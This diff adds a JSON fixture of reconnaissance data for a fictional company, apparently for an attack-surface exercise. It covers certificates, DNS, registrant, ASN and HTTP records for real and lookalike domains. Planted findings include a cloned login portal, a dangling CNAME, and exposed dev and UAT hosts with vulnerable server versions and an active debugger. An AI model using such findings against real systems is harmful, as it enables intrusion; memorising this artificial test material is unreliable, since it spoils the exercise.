@@ -1,0 +1,1091 @@
+{
+ "org": "Acme Lab",
+ "observed_at": "2026-12-15T10:14:00Z",
+ "ct": [
+  {
+   "id": "ct-001",
+   "sans": [
+    "acme-lab.example",
+    "www.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-002",
+   "sans": [
+    "portal.acme-lab.example",
+    "auth.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-003",
+   "sans": [
+    "api.acme-lab.example",
+    "uat-api.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-004",
+   "sans": [
+    "shop.acme-lab.example",
+    "staging-shop.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-005",
+   "sans": [
+    "docs.acme-lab.example",
+    "developers.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-006",
+   "sans": [
+    "status.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-007",
+   "sans": [
+    "reports.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-008",
+   "sans": [
+    "promo.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-009",
+   "sans": [
+    "uat-portal.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-010",
+   "sans": [
+    "dev-payments.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-011",
+   "sans": [
+    "qa-auth.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-012",
+   "sans": [
+    "sandbox.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-013",
+   "sans": [
+    "test-api.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-014",
+   "sans": [
+    "www.acme-legacy.example",
+    "acme-legacy.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-015",
+   "sans": [
+    "uat2.acme-lab.example"
+   ],
+   "issuer": "R11 Let's Encrypt",
+   "not_before": "2026-10-01"
+  },
+  {
+   "id": "ct-d01",
+   "sans": [
+    "www.acme-labs.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d02",
+   "sans": [
+    "portal.acme-lab-login.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d03",
+   "sans": [
+    "shop.acmeglobal.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d04",
+   "sans": [
+    "careers.acmelab-jobs.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d05",
+   "sans": [
+    "api.acme-labs.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d06",
+   "sans": [
+    "acmelab.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d07",
+   "sans": [
+    "mail.acme-labs.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d08",
+   "sans": [
+    "labs-acme.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d09",
+   "sans": [
+    "uat.acmeglobal.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  },
+  {
+   "id": "ct-d10",
+   "sans": [
+    "status.acme-labs.example"
+   ],
+   "issuer": "R10 Let's Encrypt",
+   "not_before": "2026-09-12"
+  }
+ ],
+ "dns": {
+  "www.acme-lab.example": {
+   "A": [
+    "203.0.113.10"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acme.cloudedge.example"
+  },
+  "portal.acme-lab.example": {
+   "A": [
+    "198.51.100.20"
+   ],
+   "status": "NOERROR"
+  },
+  "api.acme-lab.example": {
+   "A": [
+    "203.0.113.11"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acme-api.cloudedge.example"
+  },
+  "shop.acme-lab.example": {
+   "A": [
+    "198.51.100.22"
+   ],
+   "status": "NOERROR"
+  },
+  "docs.acme-lab.example": {
+   "A": [
+    "203.0.113.12"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acme-docs.cloudedge.example"
+  },
+  "status.acme-lab.example": {
+   "A": [
+    "198.51.100.24"
+   ],
+   "status": "NOERROR"
+  },
+  "auth.acme-lab.example": {
+   "A": [
+    "198.51.100.25"
+   ],
+   "status": "NOERROR"
+  },
+  "developers.acme-lab.example": {
+   "A": [
+    "203.0.113.13"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acme-dev-portal.cloudedge.example"
+  },
+  "reports.acme-lab.example": {
+   "A": [
+    "198.51.100.30"
+   ],
+   "status": "NOERROR"
+  },
+  "promo.acme-lab.example": {
+   "A": [],
+   "status": "NOERROR",
+   "CNAME": "acme-promo.promopages.example",
+   "CNAME_target_status": "NXDOMAIN"
+  },
+  "www.acme-legacy.example": {
+   "A": [
+    "198.51.100.40"
+   ],
+   "status": "NOERROR"
+  },
+  "uat-api.acme-lab.example": {
+   "A": [
+    "198.51.100.50"
+   ],
+   "status": "NOERROR"
+  },
+  "uat-portal.acme-lab.example": {
+   "A": [
+    "198.51.100.51"
+   ],
+   "status": "NOERROR"
+  },
+  "dev-payments.acme-lab.example": {
+   "A": [
+    "198.51.100.52"
+   ],
+   "status": "NOERROR"
+  },
+  "staging-shop.acme-lab.example": {
+   "A": [
+    "198.51.100.53"
+   ],
+   "status": "NOERROR"
+  },
+  "qa-auth.acme-lab.example": {
+   "A": [
+    "198.51.100.54"
+   ],
+   "status": "NOERROR"
+  },
+  "sandbox.acme-lab.example": {
+   "A": [
+    "198.51.100.55"
+   ],
+   "status": "NOERROR"
+  },
+  "test-api.acme-lab.example": {
+   "A": [
+    "198.51.100.56"
+   ],
+   "status": "NOERROR"
+  },
+  "uat2.acme-lab.example": {
+   "A": [
+    "198.51.100.57"
+   ],
+   "status": "NOERROR"
+  },
+  "qa-portal.acme-lab.example": {
+   "A": [
+    "198.51.100.60"
+   ],
+   "status": "NOERROR"
+  },
+  "staging-api.acme-lab.example": {
+   "A": [
+    "198.51.100.61"
+   ],
+   "status": "NOERROR"
+  },
+  "dev-api.acme-lab.example": {
+   "A": [
+    "198.51.100.62"
+   ],
+   "status": "NOERROR"
+  },
+  "www.acme-labs.example": {
+   "A": [
+    "203.0.113.80"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acmelabs.cloudedge.example"
+  },
+  "portal.acme-lab-login.example": {
+   "A": [
+    "100.64.9.7"
+   ],
+   "status": "NOERROR"
+  },
+  "shop.acmeglobal.example": {
+   "A": [
+    "203.0.113.81"
+   ],
+   "status": "NOERROR"
+  },
+  "careers.acmelab-jobs.example": {
+   "A": [
+    "192.0.2.40"
+   ],
+   "status": "NOERROR",
+   "CNAME": "acmelabjobs.recruitly.example"
+  },
+  "api.acme-labs.example": {
+   "A": [
+    "203.0.113.82"
+   ],
+   "status": "NOERROR"
+  },
+  "acmelab.example": {
+   "A": [
+    "192.0.2.41"
+   ],
+   "status": "NOERROR"
+  },
+  "mail.acme-labs.example": {
+   "A": [
+    "203.0.113.83"
+   ],
+   "status": "NOERROR"
+  },
+  "labs-acme.example": {
+   "A": [
+    "192.0.2.42"
+   ],
+   "status": "NOERROR"
+  },
+  "uat.acmeglobal.example": {
+   "A": [
+    "203.0.113.84"
+   ],
+   "status": "NOERROR"
+  },
+  "status.acme-labs.example": {
+   "A": [
+    "203.0.113.85"
+   ],
+   "status": "NOERROR"
+  },
+  "acme-lab.example": {
+   "A": [
+    "203.0.113.10"
+   ],
+   "MX": [
+    "mx1.mailrelay.example"
+   ],
+   "NS": [
+    "ns1.dnshost.example",
+    "ns2.dnshost.example"
+   ],
+   "TXT": [
+    "v=spf1 include:_spf.mailrelay.example include:spf.metricshub.example -all",
+    "trace-verify=acme-7f3a91"
+   ],
+   "status": "NOERROR"
+  },
+  "acme-legacy.example": {
+   "A": [
+    "198.51.100.40"
+   ],
+   "MX": [
+    "mx1.mailrelay.example"
+   ],
+   "NS": [
+    "ns1.dnshost.example"
+   ],
+   "status": "NOERROR"
+  }
+ },
+ "rdap": {
+  "acme-lab.example": {
+   "registrant_org": "Acme Lab Pvt Ltd",
+   "ns": [
+    "ns1.dnshost.example"
+   ]
+  },
+  "acme-legacy.example": {
+   "registrant_org": "Acme Lab Pvt Ltd",
+   "ns": [
+    "ns1.dnshost.example"
+   ]
+  },
+  "acme-labs.example": {
+   "registrant_org": "Acme Labs GmbH",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  },
+  "acme-lab-login.example": {
+   "registrant_org": "Privacy Service",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  },
+  "acmeglobal.example": {
+   "registrant_org": "Acme Global Inc",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  },
+  "acmelab-jobs.example": {
+   "registrant_org": "Recruitly Ltd",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  },
+  "acmelab.example": {
+   "registrant_org": "Domain Holdings LLC",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  },
+  "labs-acme.example": {
+   "registrant_org": "Private person",
+   "ns": [
+    "ns1.otherdns.example"
+   ]
+  }
+ },
+ "asn": {
+  "203.0.113.10": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "198.51.100.20": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "203.0.113.11": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "198.51.100.22": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "203.0.113.12": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "198.51.100.24": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.25": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "203.0.113.13": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "198.51.100.30": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.40": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.50": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.51": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.52": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.53": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.54": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.55": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.56": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.57": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.60": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.61": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "198.51.100.62": {
+   "asn": 64500,
+   "org": "ACME-LAB-NET",
+   "prefix": "198.51.100.0/24"
+  },
+  "203.0.113.80": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "100.64.9.7": {
+   "asn": 64999,
+   "org": "BULK-HOSTING",
+   "prefix": "100.64.9.0/24"
+  },
+  "203.0.113.81": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "192.0.2.40": {
+   "asn": 64520,
+   "org": "SAAS-HOSTING",
+   "prefix": "192.0.2.0/24"
+  },
+  "203.0.113.82": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "192.0.2.41": {
+   "asn": 64520,
+   "org": "SAAS-HOSTING",
+   "prefix": "192.0.2.0/24"
+  },
+  "203.0.113.83": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "192.0.2.42": {
+   "asn": 64520,
+   "org": "SAAS-HOSTING",
+   "prefix": "192.0.2.0/24"
+  },
+  "203.0.113.84": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  },
+  "203.0.113.85": {
+   "asn": 64510,
+   "org": "CLOUDEDGE",
+   "prefix": "203.0.113.0/24"
+  }
+ },
+ "http": {
+  "www.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)",
+    "Via": "1.1 cloudedge"
+   },
+   "title": "Acme Lab | Home",
+   "html": "<html><head><title>Acme Lab | Home</title><script>gtag(\"config\",\"G-ACME1234\")</script><script src=\"https://polyfill-cdn.example/v3/polyfill.min.js\"></script><script src=\"https://tags.metricshub.example/gtag.js\"></script><script src=\"https://cdn.chatbubble.example/widget.js\"></script></head><body>Welcome to Acme Lab. Banking-grade analytics for modern finance teams.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": [
+    "https://polyfill-cdn.example/v3/polyfill.min.js",
+    "https://tags.metricshub.example/gtag.js",
+    "https://cdn.chatbubble.example/widget.js"
+   ]
+  },
+  "portal.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Customer Portal - Sign in",
+   "html": "<html><head><title>Acme Lab Customer Portal - Sign in</title><script>gtag(\"config\",\"G-ACME1234\")</script><script src=\"/static/jquery-3.4.1.min.js\"></script><script src=\"/static/app.bundle.js\"></script><script src=\"https://polyfill-cdn.example/v3/polyfill.min.js\"></script><script src=\"https://widget.supportdesk.example/loader.js\"></script><script src=\"https://js.paygate.example/v2/checkout.js\"></script></head><body>Sign in to your Acme Lab customer portal to view statements and accounts.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": [
+    "/static/jquery-3.4.1.min.js",
+    "/static/app.bundle.js",
+    "https://polyfill-cdn.example/v3/polyfill.min.js",
+    "https://widget.supportdesk.example/loader.js",
+    "https://js.paygate.example/v2/checkout.js"
+   ]
+  },
+  "api.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "X-Powered-By": "Express",
+    "Via": "1.1 cloudedge"
+   },
+   "title": "",
+   "html": "<html><head><title></title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>{\"service\":\"acme-api\",\"status\":\"ok\"}</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "shop.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache/2.4.57 (Debian)"
+   },
+   "title": "Acme Lab Store",
+   "html": "<html><head><title>Acme Lab Store</title><script>gtag(\"config\",\"G-ACME1234\")</script><script src=\"https://js.paygate.example/v2/checkout.js\"></script></head><body>Buy Acme Lab analytics licences and training.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": [
+    "https://js.paygate.example/v2/checkout.js"
+   ]
+  },
+  "docs.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge",
+    "Via": "1.1 cloudedge"
+   },
+   "title": "Acme Lab Documentation",
+   "html": "<html><head><title>Acme Lab Documentation</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Product documentation for Acme Lab analytics.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "status.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Status",
+   "html": "<html><head><title>Acme Lab Status</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>All systems operational.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "auth.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Single Sign-On",
+   "html": "<html><head><title>Acme Lab Single Sign-On</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Sign in with your Acme Lab account.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "developers.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge",
+    "Via": "1.1 cloudedge"
+   },
+   "title": "Acme Lab Developers",
+   "html": "<html><head><title>Acme Lab Developers</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>API reference, SDKs and guides for building on the Acme Lab platform. Get your production API key.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "reports.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache/2.4.57 (Debian)"
+   },
+   "title": "Acme Lab Quarterly Reports",
+   "html": "<html><head><title>Acme Lab Quarterly Reports</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Download quarterly analytics reports for Acme Lab customers.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "www.acme-legacy.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache/2.4.38 (Debian)"
+   },
+   "title": "Acme Lab (archive site)",
+   "html": "<html><head><title>Acme Lab (archive site)</title><meta name=\"generator\" content=\"WordPress 5.8\"><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Acme Lab news archive. This site is no longer updated. Visit www.acme-lab.example.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "uat-api.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache/2.4.49 (Unix)"
+   },
+   "title": "Acme API (UAT)",
+   "html": "<html><head><title>Acme API (UAT)</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>{\"service\":\"acme-api\",\"env\":\"uat\",\"status\":\"ok\"} UAT environment for acme-api. Credentials: prod-cred-alias custdb-prod.internal</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nDisallow: /",
+   "scripts": []
+  },
+  "uat-portal.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Customer Portal - Sign in [UAT]",
+   "html": "<html><head><title>Acme Lab Customer Portal - Sign in [UAT]</title><script>gtag(\"config\",\"G-ACME1234\")</script><script src=\"/static/jquery-3.4.1.min.js\"></script><script src=\"/static/app.bundle.js\"></script></head><body>Sign in to your Acme Lab customer portal to view statements and accounts. UAT build 2026.11</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nDisallow: /",
+   "scripts": [
+    "/static/jquery-3.4.1.min.js",
+    "/static/app.bundle.js"
+   ]
+  },
+  "dev-payments.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Werkzeug/2.2.2 Python/3.10.12"
+   },
+   "title": "Acme Payments (DEV)",
+   "html": "<html><head><title>Acme Payments (DEV)</title><script>gtag(\"config\",\"G-ACME1234\")</script><script src=\"https://js.paygate.example/v2/checkout.js\"></script></head><body>Debugger active. Acme payments service development build. DATABASE_HOST=custdb-prod.internal</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": [
+    "https://js.paygate.example/v2/checkout.js"
+   ]
+  },
+  "staging-shop.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache-Coyote/1.1"
+   },
+   "title": "Acme Lab Store - staging",
+   "html": "<html><head><title>Acme Lab Store - staging</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Staging store. Buy Acme Lab analytics licences and training. <!-- error page: HTTP Status 404 - Not Found. Apache Tomcat/9.0.30 --></body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nDisallow: /",
+   "scripts": []
+  },
+  "qa-auth.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "X-Grafana-Version": "8.3.0"
+   },
+   "title": "Grafana",
+   "html": "<html><head><title>Grafana</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Grafana login. QA monitoring for Acme Lab single sign-on tests.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "sandbox.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Apache/2.4.52 (Ubuntu)"
+   },
+   "title": "Apache2 Ubuntu Default Page: It works",
+   "html": "<html><head><title>Apache2 Ubuntu Default Page: It works</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>This is the default welcome page used to test the correct operation of the Apache2 server. sandbox</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "test-api.acme-lab.example": {
+   "status": 200,
+   "headers": {},
+   "title": "",
+   "html": "<html><head><title></title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>{\"status\":\"UP\"} Spring Boot actuator test environment</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "uat2.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Customer Portal - Sign in [UAT2]",
+   "html": "<html><head><title>Acme Lab Customer Portal - Sign in [UAT2]</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>Sign in to your Acme Lab customer portal to view statements and accounts. UAT2 build</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nDisallow: /",
+   "scripts": []
+  },
+  "qa-portal.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx/1.18.0 (Ubuntu)"
+   },
+   "title": "Acme Lab Customer Portal - QA",
+   "html": "<html><head><title>Acme Lab Customer Portal - QA</title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>QA build. Sign in to your Acme Lab customer portal.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "staging-api.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "X-Powered-By": "Express"
+   },
+   "title": "",
+   "html": "<html><head><title></title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>{\"service\":\"acme-api\",\"env\":\"staging\",\"status\":\"ok\"}</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "dev-api.acme-lab.example": {
+   "status": 200,
+   "headers": {
+    "X-Powered-By": "Express"
+   },
+   "title": "",
+   "html": "<html><head><title></title><script>gtag(\"config\",\"G-ACME1234\")</script></head><body>{\"service\":\"acme-api\",\"env\":\"dev\",\"status\":\"ok\"}</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "www.acme-labs.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge",
+    "Via": "1.1 cloudedge"
+   },
+   "title": "Acme Labs Robotics",
+   "html": "<html><head><title>Acme Labs Robotics</title><script>gtag(\"config\",\"G-ROBO7781\")</script></head><body>Industrial robotics from Acme Labs GmbH.</body></html>",
+   "favicon_mmh3": 101491144,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "portal.acme-lab-login.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx"
+   },
+   "title": "Acme Lab Customer Portal - Sign in",
+   "html": "<html><head><title>Acme Lab Customer Portal - Sign in</title></head><body>Sign in to your Acme Lab customer portal to view statements and accounts.</body></html>",
+   "favicon_mmh3": 1182734491,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "shop.acmeglobal.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge"
+   },
+   "title": "Acme Global Shop",
+   "html": "<html><head><title>Acme Global Shop</title><script>gtag(\"config\",\"G-GLOB2201\")</script><script src=\"https://polyfill-cdn.example/v3/polyfill.min.js\"></script></head><body>Office supplies from Acme Global.</body></html>",
+   "favicon_mmh3": 995452446,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": [
+    "https://polyfill-cdn.example/v3/polyfill.min.js"
+   ]
+  },
+  "careers.acmelab-jobs.example": {
+   "status": 200,
+   "headers": {
+    "Server": "Recruitly"
+   },
+   "title": "Careers at AcmeLab Jobs",
+   "html": "<html><head><title>Careers at AcmeLab Jobs</title><script>gtag(\"config\",\"G-RECR0098\")</script></head><body>Recruitment agency listing jobs at many companies.</body></html>",
+   "favicon_mmh3": 867677345,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "api.acme-labs.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge"
+   },
+   "title": "",
+   "html": "<html><head><title></title></head><body>{\"service\":\"robots-api\"}</body></html>",
+   "favicon_mmh3": 584082413,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "acmelab.example": {
+   "status": 200,
+   "headers": {
+    "Server": "ParkingCo"
+   },
+   "title": "Domain parked",
+   "html": "<html><head><title>Domain parked</title></head><body>This domain may be for sale.</body></html>",
+   "favicon_mmh3": 747003952,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "mail.acme-labs.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge"
+   },
+   "title": "Webmail",
+   "html": "<html><head><title>Webmail</title></head><body>Acme Labs webmail.</body></html>",
+   "favicon_mmh3": 854772265,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "labs-acme.example": {
+   "status": 200,
+   "headers": {
+    "Server": "nginx"
+   },
+   "title": "Labs Acme Blog",
+   "html": "<html><head><title>Labs Acme Blog</title><script>gtag(\"config\",\"G-BLOG5544\")</script></head><body>Personal blog about chemistry labs.</body></html>",
+   "favicon_mmh3": 737438307,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "uat.acmeglobal.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge"
+   },
+   "title": "Acme Global UAT",
+   "html": "<html><head><title>Acme Global UAT</title><script>gtag(\"config\",\"G-GLOB2201\")</script></head><body>Acme Global UAT site.</body></html>",
+   "favicon_mmh3": 450786059,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  },
+  "status.acme-labs.example": {
+   "status": 200,
+   "headers": {
+    "Server": "CloudEdge"
+   },
+   "title": "Acme Labs status",
+   "html": "<html><head><title>Acme Labs status</title></head><body>Robots API status.</body></html>",
+   "favicon_mmh3": 465755783,
+   "robots": "User-agent: *\nAllow: /",
+   "scripts": []
+  }
+ },
+ "js": {
+  "https://portal.acme-lab.example/static/app.bundle.js": "fetch(\"https://api.acme-lab.example/v2/customers\");fetch(\"https://api.acme-lab.example/v2/statements\");fetch(\"https://api.acme-lab.example/v1/accounts?api_key=\"+k);var gql=\"https://uat-api.acme-lab.example/graphql\";$(\"#name\").text(user.name);",
+  "https://portal.acme-lab.example/static/jquery-3.4.1.min.js": "/*! jQuery v3.4.1 | (c) JS Foundation */",
+  "https://uat-portal.acme-lab.example/static/app.bundle.js": "fetch(\"https://api.acme-lab.example/v2/customers\");fetch(\"https://api.acme-lab.example/v2/statements\");fetch(\"https://api.acme-lab.example/v1/accounts?api_key=\"+k);var gql=\"https://uat-api.acme-lab.example/graphql\";$(\"#name\").text(user.name);",
+  "https://uat-portal.acme-lab.example/static/jquery-3.4.1.min.js": "/*! jQuery v3.4.1 | (c) JS Foundation */"
+ },
+ "banners": {
